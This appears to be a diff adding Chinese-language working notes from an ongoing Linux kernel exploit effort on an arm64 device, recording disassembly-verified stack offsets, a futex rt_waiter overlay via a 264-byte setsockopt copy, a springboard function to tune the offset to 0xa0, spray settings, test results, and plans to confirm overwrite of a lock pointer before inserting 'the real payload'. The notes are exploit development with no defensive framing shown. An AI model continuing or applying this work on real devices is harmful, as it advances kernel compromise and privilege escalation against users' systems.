@@ -4395,3 +4395,42 @@ slide.c 注释（thedavidweng/ghostlock-z3q，克隆在 /tmp/gz3q）：
    · leftmost 保持 0（不触发断言）且镜像其它字段全 0
    · 循环里零 syscall、零 printf
 ```
+
+## A313–A315（round 1079）：★★ 参考实现的精确几何与纪律（z3q 原文，同一内核版本）
+
+### A313 他们的栈几何（disasm 验证过的数字）
+```
+waiter（do_futex 内联 rt_waiter）= SP0 - 0x190
+gsr（do_ip_setsockopt 里的 264B 拷贝）  = SP0 - 0x230
+⇒ **waiter - gsr = 0xa0**
+调用链帧：sys_setsockopt 0x50 + springboard 0x10 + sock_common_setsockopt 0x10 +
+          springboard 0x10 + udp_setsockopt 0x10 + ip_setsockopt 0x30 + do_ip_setsockopt 0x190
+拷贝点：do_ip_setsockopt 里 "add x0, sp, #0x20; mov w2, #0x108; bl __arch_copy_from_user"
+他们的 wt：__arm64_sys_futex 0x70 + do_futex 0x1e0，rt_waiter 在 sp+0xc0
+```
+
+### A314 ★ 他们明确说 pselect 在 z3q 上不能用（我们设备上却能用）
+```
+"The pselect overlay cannot work on this build: its fd_set buffers span
+ [SP0-0x210, SP0-0x138) but only the first 15 qwords are user-controlled,
+ ending 8 bytes ABOVE the waiter's tree_entry."
+⇒ z3q：可控区停在 waiter 上方 8 字节；**我们设备实测是 bits = waiter-0x08、覆盖整个 waiter**
+⇒ 两边帧深度不同（我们的 futex 路径更深，waiter 在 0x3ce0 = SP0-0x320）
+```
+
+### A315 本轮实现：MCAST 的 springboard（把几何调成 0xa0）
+```
+新增 spring_setsockopt()（noinline，4×8B 局部数组 = 0x20 帧）+ 前向声明
+用法：G12_SPRING=1 G12_SOFF=0xa0 G12_BUF_OFF=0x3c40
+实测（md5=a94cc03e，SPRING+SOFF=0xa0+FILL 0x5b5b+STAMP_REPEAT=200000，不触发）：
+   rc=124，marks: rq1=-35 w_ret=0 ...  **无新 KP**（不崩）
+⇒ springboard 本身安全；下一步要用它做带标记的覆盖验证（期望 lock 读到 0x5b5b…|...）
+```
+
+### A316 下轮（对齐参考实现的三条纪律）
+```
+1) 用 MCAST+springboard（**单次 264B 拷贝**，竞态窗口远小于 pselect 的三段拷贝）
+2) W 循环喷涂（STAMP_REPEAT=200000）+ consumer **只触发一次**（G12_TRIG_N=1）
+3) 循环内零 syscall/零 printf（我们已满足：mark 全部关闭）
+验证点：crash 的 x0(lock) 是否为 0x5b5b…（覆盖确认）→ 再换成真实 payload
+```
